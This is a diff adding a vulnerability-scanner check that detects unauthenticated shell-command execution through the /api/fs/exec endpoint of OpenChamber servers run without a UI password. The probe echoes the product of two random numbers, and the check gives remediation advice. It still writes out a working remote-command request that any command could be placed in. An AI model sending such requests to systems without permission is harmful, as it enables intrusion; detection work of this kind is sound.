@@ -1,0 +1,111 @@
+# OpenChamber server reachable without a UI password: since 1.13.0 /api/fs/exec wants a project directory, which the
+# request itself names, so any visitor can still run commands. Releases before 1.13.0 are covered by CVE-2026-53975.
+# Reproduced with @openchamber/web 1.13.0 and 2.11.2. The probe only asks the shell to multiply two random numbers.
+uid: c4380fd3-6cfe-4c19-85f9-0574a7c2008f
+name: "OpenChamber without a UI password allows command execution (1.13.0 and later releases)"
+description: "OpenChamber without a UI password lets any visitor run shell commands, on 1.13.0 and later releases as well (verified up to 2.11.2): updating alone does not protect the server. The test reads the version from /api/system/info, then asks /api/fs/exec, with a project directory given in the request, to echo the product of two random numbers and reports the server when the product comes back in the output. Nothing is written on the target. Releases before 1.13.0 are reported by the CVE-2026-53975 test. A Windows server does not evaluate the arithmetic and is not reported."
+category: rce
+cves: []
+severity: critical
+confidence_base: 0.30
+tags: [openchamber, intrusive]
+services: [http, https]
+ports: [3000]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://github.com/openchamber/openchamber"
+
+steps:
+  - id: info
+    action: http_request
+    method: GET
+    path: "/api/system/info"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 15
+    store_as: info
+
+  - id: init-ver
+    action: set_var
+    var_name: ver
+    var_value: ""
+
+  - id: identify
+    action: script
+    condition: 'info.status == 200'
+    store_as: ver
+    code: |
+      let m = eregmatch("\"openchamberVersion\":\"([0-9]+(\\.[0-9]+)+)", info.body);
+      if type_of(m) == "array" && m.len() >= 2 { m[1] } else { "" }
+
+  - id: init-recent
+    action: set_var
+    var_name: recent
+    var_value: false
+
+  - id: release
+    action: script
+    condition: 'ver != ""'
+    store_as: recent
+    code: |
+      let v = split(ver, ".");
+      int(v[0]) > 1 || (int(v[0]) == 1 && int(v[1]) >= 13)
+
+  - id: init-probe
+    action: set_var
+    var_name: q
+    var_value: {body: "", marker: ""}
+
+  - id: payload
+    action: script
+    condition: 'recent == true'
+    store_as: q
+    code: |
+      let a = rand_int(10000, 99999);
+      let b = rand_int(10000, 99999);
+      #{ body: "{\"commands\":[\"echo NOCTIS$((" + a + "*" + b + "))\"],\"cwd\":\"/\"}", marker: "NOCTIS" + (a * b) }
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {status: 0, body: ""}
+
+  - id: exec
+    action: http_request
+    method: POST
+    path: "/api/fs/exec?directory=/"
+    headers:
+      Content-Type: "application/json"
+    body: '{{q.body}}'
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 20
+    condition: 'recent == true'
+    store_as: run
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: ""
+
+  - id: verdict
+    action: script
+    condition: 'recent == true && run.status == 200'
+    store_as: hit
+    code: |
+      if stridx(run.body, "\"stdout\":\"" + q.marker) >= 0 { "executed" } else { "" }
+
+  - id: command-execution
+    action: match
+    source: hit
+    pattern: '^executed$'
+    on_match:
+      finding:
+        title: "OpenChamber without UI password: any visitor can run commands"
+        description: "An unauthenticated POST to /api/fs/exec ran a shell command on the server and returned its output. Any visitor can execute arbitrary commands as the user running OpenChamber."
+        remediation: "Set a UI password (OPENCHAMBER_UI_PASSWORD) and do not set OPENCHAMBER_ALLOW_UNAUTHENTICATED_LAN and keep the server off untrusted networks. Updating alone is not enough."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "the shell evaluated the arithmetic marker sent to /api/fs/exec on OpenChamber {{ver}}"
+      stop: true
